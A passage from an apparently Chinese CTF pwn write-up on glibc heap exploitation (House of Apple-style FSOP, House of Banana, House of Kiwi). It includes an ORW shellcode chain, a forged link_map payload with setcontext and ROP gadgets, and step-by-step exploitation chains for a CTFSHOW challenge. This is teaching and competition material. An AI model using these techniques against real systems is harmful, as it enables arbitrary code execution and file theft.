class="string">&#x27;mprotect&#x27;</span>])  </span><br><span class="line"></span><br><span class="line">orw += p64(shell_addr)  </span><br><span class="line">orw += asm(shellcraft.openat2(-<span class="number">100</span>, orw_addr, orw_addr + <span class="number">0x1000</span>, <span class="number">0x18</span>))  </span><br><span class="line">orw += asm(shellcraft.read(<span class="number">3</span>, read_buf, <span class="number">0x50</span>))  </span><br><span class="line">orw += asm(shellcraft.write(<span class="number">1</span>, read_buf, <span class="number">0x50</span>))  </span><br><span class="line">orw += asm(shellcraft.exit(<span class="number">0</span>))  </span><br></pre></td></tr></table></figure>
+
+<ol>
+<li>两次 show 触发 <code>exit</code>-&gt;<code>_IO_cleanup</code>-&gt;<code>_IO_flush_all_lockp</code>刷新流，从 <code>_IO_list_all</code> 遍历</li>
+<li>校验 <code>_mode</code>,<code>_mode = 0</code>,<code>_IO_write_ptr</code>&#x3D;<code>libc.sym[&#39;_IO_list_all&#39;] - 0x20)</code>&gt;0</li>
+<li>进入 <code>_IO_OVERFLOW</code> 宏，这里我们在 vtable 填入<code>_IO_wfile_jumps_maybe_mmap</code>地址，通过校验</li>
+<li>调用 <code>_IO_wfile_overflow(fp, EOF)</code>发现<code>_wide_data-&gt;_IO_write_base == NULL</code></li>
+<li>之后会调用 <code>_IO_wdoallocbuf(fp)</code>，<code>_IO_wdoallocbuf(fp)</code>会调用 <code>_IO_WDOALLOCATE(fp)</code></li>
+<li><code>_IO_WDOALLOCATE(fp)</code> &#x3D; <code>_wide_data-&gt;doallocate</code>，这里我们篡改为<code>magic_gadgets</code></li>
+<li>执行以下代码：</li>
+</ol>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/iofile-heap-arsenal/006.png"></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">mov rbp, [rdi+<span class="number">0x48</span>]   ; rbp = [fp+<span class="number">0x48</span>] = 我们填的 ROP 链地址 (orw_addr)</span><br><span class="line">mov rax, [rbp+<span class="number">0x18</span>]    <span class="comment"># rax = orw_addr + 0x18 </span></span><br><span class="line">call   QWORD PTR [rax+<span class="number">0x28</span>]</span><br></pre></td></tr></table></figure>
+
+<ol start="8">
+<li>我们可知此时 rax &#x3D; orw_addr + 0x18 &#x3D; p64(start_addr - 0x10) ，则 rax+0x28 &#x3D; start_addr + 0x18</li>
+<li><code>0x18: p64(leave_ret)</code>，当前 rbp &#x3D; orw_addr，会进行栈迁移到 ORW 链去获取 flag。</li>
+</ol>
+<h3 id="House-Of-Banana："><a href="#House-Of-Banana：" class="headerlink" title="House_Of_Banana："></a>House_Of_Banana：</h3><h4 id="House-of-banana-利用背景："><a href="#House-of-banana-利用背景：" class="headerlink" title="House_of_banana 利用背景："></a>House_of_banana 利用背景：</h4><p>glibc2.28之后更新了关于unsorted bin的bk指针的检查，导致我们不能在用unsortedbin attack来实现任意地址写一个较大值了</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">/* remove <span class="keyword">from</span> unsorted <span class="built_in">list</span> */</span><br><span class="line">**<span class="keyword">if</span>** (__glibc_unlikely (bck-&gt;fd != victim))  </span><br><span class="line">malloc_printerr (<span class="string">&quot;malloc(): corrupted unsorted chunks 3&quot;</span>);</span><br></pre></td></tr></table></figure>
+
+<p>此时我们能够利用的还有large bin attack，例如house of storm，但是随着glibc版本的提高，更新了许多对于largebin的检查，导致了之前的一些largebin attack的手法失效了</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">if</span> (__glibc_unlikely (size &lt;= <span class="number">2</span> * SIZE_SZ)</span><br><span class="line">    || __glibc_unlikely (size &gt; av-&gt;system_mem))</span><br><span class="line">    malloc_printerr (<span class="string">&quot;malloc(): invalid size (unsorted)&quot;</span>);</span><br><span class="line"><span class="keyword">if</span> (__glibc_unlikely (chunksize_nomask (next) &lt; <span class="number">2</span> * SIZE_SZ)</span><br><span class="line">              || __glibc_unlikely (chunksize_nomask (next) &gt; av-&gt;system_mem))</span><br><span class="line">    malloc_printerr (<span class="string">&quot;malloc(): invalid next size (unsorted)&quot;</span>);</span><br><span class="line"><span class="keyword">if</span> (__glibc_unlikely ((prev_size (next) &amp; ~(SIZE_BITS)) != size))</span><br><span class="line">    malloc_printerr (<span class="string">&quot;malloc(): mismatching next-&gt;prev_size (unsorted)&quot;</span>);</span><br><span class="line"><span class="keyword">if</span> (__glibc_unlikely (bck-&gt;fd != victim)</span><br><span class="line">              || __glibc_unlikely (victim-&gt;fd != unsorted_chunks (av)))</span><br><span class="line">    malloc_printerr (<span class="string">&quot;malloc(): unsorted double linked list corrupted&quot;</span>);</span><br><span class="line"><span class="keyword">if</span> (__glibc_unlikely (prev_inuse (next)))</span><br><span class="line">    malloc_printerr (<span class="string">&quot;malloc(): invalid next-&gt;prev_inuse (unsorted)&quot;</span>);</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">if</span> ((<span class="type">unsigned</span> <span class="type">long</span>) size</span><br><span class="line">              == (<span class="type">unsigned</span> <span class="type">long</span>) chunksize_nomask (fwd))</span><br><span class="line">    <span class="comment">/* Always insert in the second position.  */</span></span><br><span class="line">    fwd = fwd-&gt;fd;</span><br><span class="line"><span class="keyword">else</span></span><br><span class="line">&#123;</span><br><span class="line">    victim-&gt;fd_nextsize = fwd;</span><br><span class="line">    victim-&gt;bk_nextsize = fwd-&gt;bk_nextsize;</span><br><span class="line">    <span class="keyword">if</span> (__glibc_unlikely (fwd-&gt;bk_nextsize-&gt;fd_nextsize != fwd))</span><br><span class="line">        malloc_printerr (<span class="string">&quot;malloc(): largebin double linked list corrupted (nextsize)&quot;</span>);</span><br><span class="line">    fwd-&gt;bk_nextsize = victim;</span><br><span class="line">    victim-&gt;bk_nextsize-&gt;fd_nextsize = victim;</span><br><span class="line">&#125;</span><br><span class="line">bck = fwd-&gt;bk;</span><br><span class="line"><span class="keyword">if</span> (bck-&gt;fd != fwd)</span><br><span class="line">    malloc_printerr (<span class="string">&quot;malloc(): largebin double linked list corrupted (bk)&quot;</span>);</span><br></pre></td></tr></table></figure>
+
+<p>高版本largebin attack 在高版本只能从下面这个分支利用：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">/* maintain large bins in sorted order */</span></span><br><span class="line"><span class="keyword">if</span> (fwd != bck)                </span><br><span class="line">&#123;                  </span><br><span class="line">    <span class="comment">/* Or with inuse bit to speed comparisons */</span></span><br><span class="line">    size |= PREV_INUSE;                  </span><br><span class="line">    <span class="comment">/* if smaller than smallest, bypass loop below */</span></span><br><span class="line">    assert (chunk_main_arena (bck-&gt;bk));                  </span><br><span class="line">    <span class="keyword">if</span> ((<span class="type">unsigned</span> <span class="type">long</span>) (size)</span><br><span class="line">        &lt; (<span class="type">unsigned</span> <span class="type">long</span>) chunksize_nomask (bck-&gt;bk))</span><br><span class="line">    &#123;                      </span><br><span class="line">        fwd = bck;                      </span><br><span class="line">        bck = bck-&gt;bk;</span><br><span class="line">        victim-&gt;fd_nextsize = fwd-&gt;fd;                      </span><br><span class="line">        victim-&gt;bk_nextsize = fwd-&gt;fd-&gt;bk_nextsize;                      </span><br><span class="line">        fwd-&gt;fd-&gt;bk_nextsize = victim-&gt;bk_nextsize-&gt;fd_nextsize = victim;                    </span><br><span class="line">    &#125;                  </span><br><span class="line">    <span class="keyword">else</span>                    </span><br><span class="line">    &#123;                      </span><br><span class="line">        <span class="comment">//......                  </span></span><br><span class="line">    &#125;                  </span><br><span class="line">    <span class="comment">//......             </span></span><br><span class="line">&#125;</span><br><span class="line">‘</span><br></pre></td></tr></table></figure>
+
+<p>这种利用方法要求双链表中至少存在一个 largebin chunk 并且新链入的 largebin chunk 必须比目前在largebin 中最小的 chunk 还小，此时将新链入的 largebin chunk 的 bk_nextsize 指针修改为目标地址就可已实现一次任意地址写堆地址。</p>
+<p>在该分支利用largebin attack，只是完成往任意地址写一个堆地址的作用，因为在这里<code>bck-&gt;bk</code>才是我们的 large bin，因此我们能够控制的也就是这个分支中的<code>fwd-&gt;fd-&gt;bk_nextsize</code>，而完成写的操作是在另一个分支的<code>fwd-&gt;fd-&gt;bk_nextsize = victim-&gt;bk_nextsize-&gt;fd_nextsize = victim;</code> 这句中，即可以往任意地址写上这个unsorted bin chunk堆的地址。而以前旧版large bin attack是可以往任意的两个地址写两个堆地址。</p>
+<h4 id="House-of-banana-利用条件："><a href="#House-of-banana-利用条件：" class="headerlink" title="House_of_banana 利用条件："></a>House_of_banana 利用条件：</h4><ol>
+<li>glibc2.23——至今</li>
+<li>程序能实现若干次large bin attack</li>
+<li>程序能够调用exit结束</li>
+</ol>
+<h4 id="House-of-banana-利用分析："><a href="#House-of-banana-利用分析：" class="headerlink" title="House_of_banana 利用分析："></a>House_of_banana 利用分析：</h4><p>程序通过exit退出时，会调用一个名叫 <code>rtld_global</code> 的结构体中的一系列函数来进行诸如恢复寄存器，清除缓冲区等操作，之后会进入 <code>__run_exit_handlers</code>，再到动态链接器的 <code>_dl_fini()</code>。 <code>_dl_fini</code> 会遍历 <code>_rtld_global</code> 里记录的已加载模块链表，逐个处理每个 DSO 的析构函数。</p>
+<p><code>rtld_global</code>结构体里面会遍历<code>link_map</code>结构体，其中<code>rtld_global</code>中的<code>_ns_loaded</code>指向<code>link_map</code>结构体的头节点。通过劫持<code>link_map</code>结构体就能实现函数调用。</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">rtld_global -&gt; _ns_loaded -&gt; link_map -&gt; ((<span class="type">fini_t</span>) <span class="built_in">array</span>[i]) ()</span><br></pre></td></tr></table></figure>
+
+<p>下面来分析一下<code>rtld_global</code>结构体 , <code>rtld_global</code>结构体组成也是非常复杂的，</p>
+<p>而这个结构体里面存放的是<code>elf</code>文件各段的符号结构体 <code>_dl_ns</code>，而这个符号结构体里面又套的有结构体，我们关注的是里面的 <code>fini_array</code> 段的动态链接结构体指针，而这个指针又会在  <code>_dl_fini</code> 中被使用。</p>
+<p>当调用到 <code>_dl_fini</code> 函数时，会执行每个 so 中注册的 fini 函数：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br></pre></td><td class="code"><pre><span class="line"><span class="class"><span class="keyword">struct</span> <span class="title">link_map</span> &#123;</span></span><br><span class="line">    Elf64_Addr l_addr;                <span class="comment">// +0x00 (0)   : 共享对象的基地址差值 (实际加载地址与ELF Header指定地址的差)</span></span><br><span class="line">    <span class="type">char</span> *l_name;                     <span class="comment">// +0x08 (8)   : 指向库路径/名字字符串的指针</span></span><br><span class="line">    Elf64_Dyn *l_ld;                  <span class="comment">// +0x10 (16)  : 指向该对象的 .dynamic 段</span></span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">link_map</span> *<span class="title">l_next</span>;</span>          <span class="comment">// +0x18 (24)  : 指向双向链表中的下一个 link_map 节点</span></span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">link_map</span> *<span class="title">l_prev</span>;</span>          <span class="comment">// +0x20 (32)  : 指向双向链表中的上一个 link_map 节点</span></span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">link_map</span> *<span class="title">l_real</span>;</span>          <span class="comment">// +0x28 (40)  : 指向真实的 link_map（通常用于符号解析）</span></span><br><span class="line">    L4_Word l_ns;                     <span class="comment">// +0x30 (48)  : 命名空间 ID (Namespace ID)</span></span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">libname_list</span> *<span class="title">l_libname</span>;</span>   <span class="comment">// +0x38 (56)  : 该对象的别名列表</span></span><br><span class="line">    Elf64_Dyn *l_info[<span class="number">76</span>] = &#123;         <span class="comment">// +0x40 (64)  : .dynamic 节各个 DT_* 标签的快速索引数组</span></span><br><span class="line"> </span><br><span class="line"> <span class="comment">/*     </span></span><br><span class="line"><span class="comment">        [13] = l_info[DT_FINI],       // +0xa8 (168) : 指向 DT_FINI 动态项</span></span><br><span class="line"><span class="comment">        </span></span><br><span class="line"><span class="comment">        [26] = l_info[DT_FINI_ARRAY], // +0x110 (272): 指向 DT_FINI_ARRAY 动态项</span></span><br><span class="line"><span class="comment">        [27] = l_info[27],            // +0x118 (280): 指向 DT_INIT_ARRAYSZ 动态项</span></span><br><span class="line"><span class="comment">        [28] = l_info[DT_FINI_ARRAYSZ]// +0x120 (288): 指向 DT_FINI_ARRAYSZ 动态项</span></span><br><span class="line"><span class="comment"> */</span></span><br><span class="line">        </span><br><span class="line">    &#125;;</span><br><span class="line">    <span class="type">const</span> Elf64_Phdr *l_phdr;         <span class="comment">// +0x2a0 (672): 指向程序头表 (Program Header Table)</span></span><br><span class="line">    Elf64_Addr l_entry;               <span class="comment">// +0x2a8 (680): 入口点地址</span></span><br><span class="line">    Elf64_Half l_phnum;               <span class="comment">// +0x2b0 (688): 程序头表项数量</span></span><br><span class="line">    Elf64_Half l_ldnum;               <span class="comment">// +0x2b2 (690): 动态节项数量</span></span><br><span class="line">    </span><br><span class="line">    <span class="comment">/* ... glibc 内部私有字段（搜索列表、符号哈希表、TLS 结构等）... */</span></span><br><span class="line">&#125;;</span><br></pre></td></tr></table></figure>
+
+<p>在 <code>link_map</code> 结构体中，<code>l_info</code> 是一个指针数组，它的元素指向的是 <code>Elf64_Dyn</code> 结构体，而不是直接指向数据值（<font style="color:#DF2A3F;">而且是每个 l_info 都对应一个不同的</font><code>&lt;font style=&quot;color:#DF2A3F;&quot;&gt;Elf64_Dyn&lt;/font&gt;</code>）。<code>Elf64_Dyn</code> 结构体的大小为 16 字节，定义如下：这里<code> l_info</code> 是我们可以控制的，就可以利用其中的 Dyn 结构体。</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">typedef</span> <span class="class"><span class="keyword">struct</span> &#123;</span></span><br><span class="line">    Elf64_Sxword d_tag; <span class="comment">/* 8 字节：动态节类型，例如 DT_FINI_ARRAYSZ */</span></span><br><span class="line">    <span class="class"><span class="keyword">union</span> &#123;</span></span><br><span class="line">        Elf64_Xword d_val; <span class="comment">/* 8 字节：数值（如数组大小） */</span></span><br><span class="line">        Elf64_Addr  d_ptr; <span class="comment">/* 8 字节：指针（如数组基址） */</span></span><br><span class="line">    &#125; d_un;</span><br><span class="line">&#125; Elf64_Dyn;</span><br></pre></td></tr></table></figure>
+
+<h4 id="l-info-DT-FINI-ARRAY-："><a href="#l-info-DT-FINI-ARRAY-：" class="headerlink" title="l_info[DT_FINI_ARRAY]："></a>l_info[DT_FINI_ARRAY]：</h4><p><code>l_info[DT_FINI_ARRAY]-&gt;d_ptr</code>指向的是<code>.fini_array</code>数组在内存中的起始的地址，<code>_info[DT_FINI_ARRAY]-&gt;d_ptr</code>&#x3D;<code>l_next + 0x110 + 0x8</code></p>
+<h5 id="l-info-DT-FINI-ARRAYSZ-："><a href="#l-info-DT-FINI-ARRAYSZ-：" class="headerlink" title="l_info[DT_FINI_ARRAYSZ]："></a>l_info[DT_FINI_ARRAYSZ]：</h5><p>在 x64 架构下一个指针是 0x8 个字节，会按照<code>l_info[DT_FINI_ARRAYSZ]-&gt;d_val</code>来规定 <code>fini[k]</code> 的 k 值</p>
+<p><code>fink[0]</code> 就位于 <code>.fini_array + 0x0</code> 的位置，以此类推 <code>fink[k]</code> 就位于 <code>.fini_array+0x8*k</code>，后面会说到<code>.fini_array</code>的起始地址由<code>l_info[DT_FINI_ARRAY]-&gt;d_ptr</code>确定。</p>
+<p><code>l_info[DT_FINI_ARRAYSZ] 值 + 0x8 = l_info[DT_FINI_ARRAYSZ]-&gt;d_val</code></p>
+<p> 在 Glibc 的 <code>_dl_fini</code> 函数中，调用 <code>.fini_array</code> 里的函数是严格倒序的，<font style="color:#DF2A3F;">也就是从后往前执行。</font></p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">/*     </span></span><br><span class="line"><span class="comment">       [13] = l_info[DT_FINI],       // +0xa8 (168) : 指向 DT_FINI 动态项</span></span><br><span class="line"><span class="comment">       </span></span><br><span class="line"><span class="comment">       [26] = l_info[DT_FINI_ARRAY], // +0x110 (272): 指向 DT_FINI_ARRAY 动态项</span></span><br><span class="line"><span class="comment">       [27] = l_info[27],            // +0x118 (280): 指向 DT_INIT_ARRAYSZ 动态项</span></span><br><span class="line"><span class="comment">       [28] = l_info[DT_FINI_ARRAYSZ]// +0x120 (288): 指向 DT_FINI_ARRAYSZ 动态项</span></span><br><span class="line"><span class="comment">*/</span></span><br></pre></td></tr></table></figure>
+
+<h4 id="例：CTFSHOW-元旦水友杯-2024-Heap-Harmony-Festivity"><a href="#例：CTFSHOW-元旦水友杯-2024-Heap-Harmony-Festivity" class="headerlink" title="例：CTFSHOW_元旦水友杯_2024_Heap_Harmony_Festivity"></a>例：CTFSHOW_元旦水友杯_2024_Heap_Harmony_Festivity</h4><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br></pre></td><td class="code"><pre><span class="line">rtld_global = libc_base + <span class="number">0x222060</span></span><br><span class="line"></span><br><span class="line">link_map = flat(&#123;</span><br><span class="line">    <span class="number">0x000</span>: <span class="number">0</span>,                                  <span class="comment"># l_addr</span></span><br><span class="line">    <span class="number">0x008</span>: rtld_global + <span class="number">0x16e0</span>,              <span class="comment"># l_real / l_name</span></span><br><span class="line">    <span class="number">0x010</span>: <span class="number">0</span>,</span><br><span class="line">    <span class="number">0x018</span>: chunk_base,                         <span class="comment"># l_next</span></span><br><span class="line">    <span class="comment"># 0x020..0x0f8 自动填充 \x00 (28 个 p64(0))</span></span><br><span class="line">    <span class="number">0x100</span>: chunk_base + <span class="number">0x110</span>,                 <span class="comment"># l_info[DT_FINI_ARRAY]</span></span><br><span class="line">    <span class="number">0x108</span>: chunk_base + <span class="number">0x130</span>,                 <span class="comment"># l_info[DT_FINI_ARRAY]-&gt;d_ptr</span></span><br><span class="line">    <span class="number">0x110</span>: chunk_base + <span class="number">0x120</span>,                 <span class="comment"># l_info[DT_FINI_ARRAYSZ]</span></span><br><span class="line">    <span class="number">0x118</span>: <span class="number">0x20</span>,                               <span class="comment"># l_info[DT_FINI_ARRAYSZ]-&gt;d_val</span></span><br><span class="line">    <span class="number">0x120</span>: <span class="string">b&quot;flag\x00\x00\x00\x00&quot;</span>,            <span class="comment"># </span></span><br><span class="line">    <span class="number">0x128</span>: chunk_base,                         <span class="comment"># </span></span><br><span class="line">    <span class="number">0x130</span>: setcontext_3d,                      <span class="comment"># array[0] -&gt; setcontext</span></span><br><span class="line">    <span class="number">0x138</span>: pop_rdi + <span class="number">1</span>,                        <span class="comment"># array[1] -&gt; ret (stack align)</span></span><br><span class="line"></span><br><span class="line">    <span class="number">0x1a0</span>: <span class="number">0</span>,                                  <span class="comment"># [rdx+0x68] rdi</span></span><br><span class="line">    <span class="number">0x1a8</span>: chunk_base + <span class="number">0x1f8</span>,                 <span class="comment"># [rdx+0x70] rsi</span></span><br><span class="line"></span><br><span class="line">    <span class="number">0x1c0</span>: <span class="number">0x100</span>,                              <span class="comment"># [rdx+0x88] rdx</span></span><br><span class="line"></span><br><span class="line">    <span class="number">0x1d8</span>: chunk_base + <span class="number">0x1f8</span>,                 <span class="comment"># [rdx+0xa0] rsp</span></span><br><span class="line">    <span class="number">0x1e0</span>: libc.sym[<span class="string">&quot;read&quot;</span>],                   <span class="comment"># [rdx+0xa8] rip -&gt; read</span></span><br><span class="line">    </span><br><span class="line">    <span class="number">0x308</span>: <span class="number">0x800000000</span>                         <span class="comment"># shadow-stack test mask</span></span><br><span class="line">&#125;, length=<span class="number">0x418</span>, filler=<span class="string">b&#x27;\x00&#x27;</span></span><br><span class="line">)</span><br></pre></td></tr></table></figure>
+
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/iofile-heap-arsenal/007.png"></p>
+<p>这里提醒一点：<code>rtld_global = libc_base + 0x222060</code></p>
+<p>有时候远程的 <code>_rtld_global</code>的偏移与本地不一样，可能会在地址的第2字节处发生变化，因此可以爆破 16 种可能得到远程环境的精确偏移，多试一试。</p>
+<p>直接 gdb 本地调试比较抽象，每次调试出来的都是 0x228060，如上图：</p>
+<p>但是直接在 exp 中下断点，就能调出来对应的 0x222060，如下图：</p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/iofile-heap-arsenal/008.png"></p>
+<!-- 这是一张图片，ocr 内容为： -->
+<p><img src="/HFTTC.github.io/images/pwn/iofile-heap-arsenal/009.png"></p>
+<h5 id="简单解释-linkmap-中伪造的数据："><a href="#简单解释-linkmap-中伪造的数据：" class="headerlink" title="简单解释 linkmap 中伪造的数据："></a>简单解释 linkmap 中伪造的数据：</h5><ol>
+<li>伪造 <code>l_addr = 0</code></li>
+<li>伪造 <code>l_real</code></li>
+<li>伪造 <code>l_next</code>为当前自身 <code>link_map</code> 地址，触发 exit 进行遍历的时候就会跳转到这里作为 linkmap 头，本身并不被迭代。</li>
+<li><code>l_info[DT_FINI_ARRAY]</code>指向其 Dyn 结构体就是<code>l_next + 0x110 = chunk_base + 0x110</code>，也就是 <code>linkmap_flat</code> 内部的 0x100，以 0x100 处为 Dyn 结构体，0x108 即为<code>l_info[DT_FINI_ARRAY]-&gt;d_ptr</code>，相当于解引用了一个二级指针指向 <code>chunk_base+0x130</code>作为<code>.fini</code> 数组起始位置</li>
+<li>同理<code>l_info[DT_FINI_ARRAYSZ]</code>指向其 Dyn 结构体即为<code>chunk_base + 0x120</code>，相当于 flat 内部的 0x110，<code>l_info[DT_FINI_ARRAYSZ]-&gt;d_val</code>即为 0x118，拿到数组大小 0x20，相当于四个指针数组。</li>
+<li><code>l_init_called</code>篡改为<code>0x800000000</code></li>
+</ol>
+<h4 id="利用链："><a href="#利用链：" class="headerlink" title="利用链："></a>利用链：</h4><ol>
+<li>利用 <code>largebin_attack</code> 把 <code>_rtld_global</code> 指向堆上伪造的 <code>link_map</code></li>
+<li>触发 <code>exit(0)</code>执行 <code>__run_exit_handlers</code>-&gt;<code>_dl_fini</code>-&gt;遍历 <code>link_map</code></li>
+<li>遍历 <code>link_map</code> 时发现<code> l_next</code> 将下一个 <code>link_map</code> 伪造到了堆头</li>
+<li><code>l_info[DT_FINI_ARRAY]-&gt;d_ptr</code>确定<code>.fini</code> 指针数组的起始地址</li>
+<li><code>l_info[DT_FINI_ARRAYSZ]-&gt;d_val</code>利用大小确定指针数组个数</li>
+<li><code>.fini</code> 逆序执行指针数组，ret 进行栈对齐，然后执行 <code>setcontext+0x61</code>恢复寄存器</li>
+<li>通过布置寄存器执行<code>read(0, chunk_base + 0x1f8, 0x100)</code></li>
+<li>然后 <code>io.sendline(orw)</code>，read 执行完之后会闭栈，会跳转到 rsp&#x2F;rip 并执行，也就是我们布置的 ORW 链，这样子我们就可以拿到本题目的 flag。</li>
+</ol>
+<h3 id="House-Of-Kiwi："><a href="#House-Of-Kiwi：" class="headerlink" title="House Of Kiwi："></a>House Of Kiwi：</h3><p>适用于 glibc2.23-glibc2.35 (漏洞所需要的malloc_assert函数在2.36中被修改,而在2.37中则完全被删除)  </p>
+<h4 id="House-of-Kiwi-利用背景"><a href="#House-of-Kiwi-利用背景" class="headerlink" title="House of Kiwi 利用背景"></a>House of Kiwi 利用背景</h4><p>在 glibc 2.29 之后，当题目开启了沙箱，利用思路一般有两种，一种是劫持 __free_hook，然后利用 gadgets 进行栈迁移，另一种是劫持 __malloc_hook 为 setcontext + 61 利用 SetContext 攻击并劫持 IO_list_all 链，之后调用 exit 函数，让 _IO_cleanup 函数进行缓冲区的刷新去读取 flag。</p>
+<p>但并非程序中都存在 exit 或是通过 syscall 调用的 exit，那么我们也就没有机会去调用 _IO_cleanup 刷新缓冲区。在 glibc2.34 之后又禁用了大部分的 hook 以保证安全性，那么我们就没办法利用上述方法。那么接下来就需要运用 House of Kiwi 了。</p>
+<h4 id="利用原理："><a href="#利用原理：" class="headerlink" title="利用原理："></a>利用原理：</h4><p>由于题目限制，我们无法返回 main 函数，也无法调用 exit 函数，那么我们就只能触发 malloc_assert 刷新 IO 流</p>
+<h5 id="触发-malloc-assert"><a href="#触发-malloc-assert" class="headerlink" title="触发 malloc_assert"></a>触发 malloc_assert</h5><p>在常规的 FSOP 链中有一个 _int_malloc 函数， 当所有的 Bins 都没有合适的空闲内存，且 Top Chunk 的大小不足以满足当前用户请求分配的内存大小时，_int_malloc 就会放弃内部搜索，调用 sysmalloc(nb, av) 向操作系统申请扩容堆空间。 当进入 sysmalloc 后，glibc 并不直接去扩容，而是会先对旧的Top Chunk 进行安全校验：  </p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">assert ((old_top == initial_top (av) &amp;&amp; old_size == <span class="number">0</span>) ||</span><br><span class="line">        ((<span class="type">unsigned</span> <span class="type">long</span>) (old_size) &gt;= MINSIZE &amp;&amp;</span><br><span class="line">         prev_inuse (old_top) &amp;&amp;</span><br><span class="line">         ((<span class="type">unsigned</span> <span class="type">long</span>) old_end &amp; (pagesize - <span class="number">1</span>)) == <span class="number">0</span>));</span><br></pre></td></tr></table></figure>
+
+<p><font style="color:#585A5A;">此时会对该 Top Chunk 进行合法判断，满足下列条件之一：通过该判断就可以成功触发 malloc_assert 函数，进行之后的攻击</font></p>
+<ol>
+<li><font style="color:#585A5A;">它是刚初始化的堆（old_size &#x3D;&#x3D; 0）。</font></li>
+<li><font style="color:#585A5A;">它是一个正常使用中的 Top Chunk，且必须同时满足：</font><ul>
+<li><font style="color:#585A5A;">old_size &gt;&#x3D; MINSIZE (通常是 0x20 字节)</font></li>
+<li><font style="color:#585A5A;">prev_inuse(old_top) 标志位必须为 1 (Top chunk 之前的块总是被视为已使用的)</font></li>
+<li><font style="color:#585A5A;">old_end 必须是页对齐的（4KB 对齐）。</font></li>
+</ul>
+</li>
+</ol>
+<h5 id="malloc-assert"><a href="#malloc-assert" class="headerlink" title="malloc_assert"></a>malloc_assert</h5><figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">static</span> <span class="type">void</span></span><br><span class="line">__malloc_assert (<span class="type">const</span> <span class="type">char</span> *assertion, <span class="type">const</span> <span class="type">char</span> *file, <span class="type">unsigned</span> <span class="type">int</span> line,</span><br><span class="line">       <span class="type">const</span> <span class="type">char</span> *function)</span><br><span class="line">&#123;</span><br><span 